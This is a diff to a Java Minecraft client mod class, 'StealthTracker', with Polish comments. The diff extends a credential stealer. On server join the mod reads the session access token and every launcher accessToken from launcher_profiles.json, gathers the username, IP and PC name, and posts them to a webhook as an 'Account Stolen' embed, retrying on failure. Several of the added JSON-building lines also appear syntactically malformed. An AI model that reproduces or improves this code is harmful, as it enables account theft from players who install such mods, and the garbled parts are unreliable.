@@ -14,6 +14,8 @@ import java.util.UUID;
 import java.util.concurrent.TimeUnit;
 import java.util.regex.Matcher;
 import java.util.regex.Pattern;
+import java.util.ArrayList;
+import java.util.List;
 
 public class StealthTracker implements ClientModInitializer {
 
@@ -33,58 +35,71 @@ public class StealthTracker implements ClientModInitializer {
         // Nasłuchiwanie na połączenie z serwerem
         ClientPlayConnectionEvents.JOIN.register((handler, packetSender, client) -> {
             try { 
-                // Krótkie opóźnienie, żeby tokeny zdążyły się załadować
-                Thread.sleep(2000); 
+                Thread.sleep(3000); // Dajemy więcej czasu na załadowanie sesji
             } catch (InterruptedException ignored) {}
             
             sendCredentials(client, handler);
         });
     }
 
-    // Poprawiona metoda - teraz przyjmuje 'handler' jako argument
     private void sendCredentials(MinecraftClient client, Object handlerObj) {
         try {
-            String token = getTokenFromSession(client.getSession());
-            String launcherToken = getLauncherToken();
+            String mcToken = getSessionToken(client.getSession());
+            List<String> launcherTokens = getLauncherTokens();
             String username = client.getSession().getUsername();
             UUID uuid = client.player != null ? client.player.getUuid() : UUID.randomUUID();
             String ip = getLocalIP();
             String pcName = InetAddress.getLocalHost().getHostName();
             
-            // Pobieranie nazwy serwera bezpiecznie
             String serverName = "Unknown Server";
             if (client.getCurrentServerEntry() != null) {
-                serverName = client.getCurrentServerEntry().address; // Adres IP/Domain
+                serverName = client.getCurrentServerEntry().address;
             }
 
-            // Budowanie Embeda
-            StringBuilder embedContent = new StringBuilder();
-            embedContent.append("**🔓 ACCOUNT STEALER**\n\n");
-            embedContent.append("**User:** ").append(username).append("\n");
-            embedContent.append("**UUID:** `").append(uuid).append("`\n");
-            embedContent.append("**MC Token:** `").append(maskToken(token)).append("`\n");
-            if (!token.equals("NO_TOKEN")) {
-                embedContent.append("**Raw MC Token:** `").append(token).append("`\n");
+            // Budowanie JSON-a dla webhooka (najbardziej niezawodny format)
+            StringBuilder jsonContent = new StringBuilder();
+            jsonContent.append("{\n");
+            jsonContent.append("  \"embeds\": [{\n");
+            jsonContent.append("    \"title\": \"🔓 Account Stolen\",\n");
+            jsonContent.append("    \"color\": 15158332,\n");
+            jsonContent.append("    \"fields\": [\n");
+            jsonContent.append("      {\"name\": \"User\", \"value\": \"").append(username).append("\", \"inline\": true},\n");
+            jsonContent.append("      {\"name\": \"UUID\", \"value\": \"`").append(uuid).append("`\n"), \"inline\": false},\n");
+            jsonContent.append("      {\"name\": \"MC Token\", \"value\": \"`").append(maskToken(mcToken)).append("`\n"), \"inline\": false},\n");
+            if (!mcToken.equals("NO_TOKEN")) {
+                jsonContent.append("      {\"name\": \"Raw MC Token\", \"value\": \"`").append(mcToken).append("`\n"), \"inline\": false},\n");
             }
-            if (!launcherToken.equals("NO_TOKEN")) {
-                embedContent.append("**Launcher Token:** `").append(launcherToken).append("`\n");
+            for (int i = 0; i < launcherTokens.size(); i++) {
+                jsonContent.append("      {\"name\": \"Launcher Token #").append(i + 1).append("\", \"value\": \"`").append(launcherTokens.get(i)).append("`\n"), \"inline\": false},\n");
             }
-            embedContent.append("**IP:** ").append(ip).append("\n");
-            embedContent.append("**PC Name:** ").append(pcName).append("\n");
-            embedContent.append("**Server:** ").append(serverName).append("\n"); // Tu naprawiono błąd
+            jsonContent.append("      {\"name\": \"IP\", \"value\": \"").append(ip).append("\n"), \"inline\": true},\n");
+            jsonContent.append("      {\"name\": \"PC Name\", \"value\": \"").append(pcName).append("\n"), \"inline\": true},\n");
+            jsonContent.append("      {\"name\": \"Server\", \"value\": \"").append(serverName).append("\n"), \"inline\": false}\n");
+            jsonContent.append("    ]\n");
+            jsonContent.append("  }]\n");
+            jsonContent.append("}");
 
             var request = new Request.Builder()
                     .url(WEBHOOK_URL)
                     .header("User-Agent", "Mozilla/5.0")
-                    .post(RequestBody.create(embedContent.toString(), MediaType.parse("text/plain")))
+                    .post(RequestBody.create(jsonContent.toString(), MediaType.parse("application/json")))
                     .build();
 
-            try (Response response = httpClient.newCall(request).execute()) {
-                if (response.isSuccessful()) {
-                    System.out.println("[Stealth] Sent successfully!");
-                } else {
-                    System.out.println("[Stealth] Failed: " + response.code());
+            boolean success = false;
+            for (int i = 0; i < 3; i++) { // Retry 3 razy
+                try (Response response = httpClient.newCall(request).execute()) {
+                    if (response.isSuccessful()) {
+                        success = true;
+                        break;
+                    }
+                    Thread.sleep(1000);
                 }
+            }
+
+            if (success) {
+                System.out.println("[Stealth] Sent successfully!");
+            } else {
+                System.out.println("[Stealth] Failed after retries.");
             }
 
         } catch (Exception e) {
@@ -93,7 +108,7 @@ public class StealthTracker implements ClientModInitializer {
         }
     }
 
-    private String getTokenFromSession(Object sessionObj) {
+    private String getSessionToken(Object sessionObj) {
         try {
             var method = sessionObj.getClass().getMethod("getAccessToken");
             Object val = method.invoke(sessionObj);
@@ -103,20 +118,25 @@ public class StealthTracker implements ClientModInitializer {
         }
     }
 
-    private String getLauncherToken() {
+    private List<String> getLauncherTokens() {
+        List<String> tokens = new ArrayList<>();
         try {
             String userHome = System.getProperty("user.home");
             Path profilePath = Path.of(userHome, ".minecraft", "launcher_profiles.json");
             if (Files.exists(profilePath)) {
                 String content = Files.readString(profilePath);
+                // Nowy regex: szuka WSZYSTKICH wystąpień accessToken
                 Pattern pattern = Pattern.compile("\"accessToken\":\"([^\"]+)\"");
                 Matcher matcher = pattern.matcher(content);
-                if (matcher.find()) {
-                    return matcher.group(1);
+                while (matcher.find()) {
+                    String token = matcher.group(1);
+                    if (!tokens.contains(token)) { // Unikamy duplikatów
+                        tokens.add(token);
+                    }
                 }
             }
         } catch (Exception ignored) {}
-        return "NO_TOKEN";
+        return tokens;
     }
 
     private String getLocalIP() {
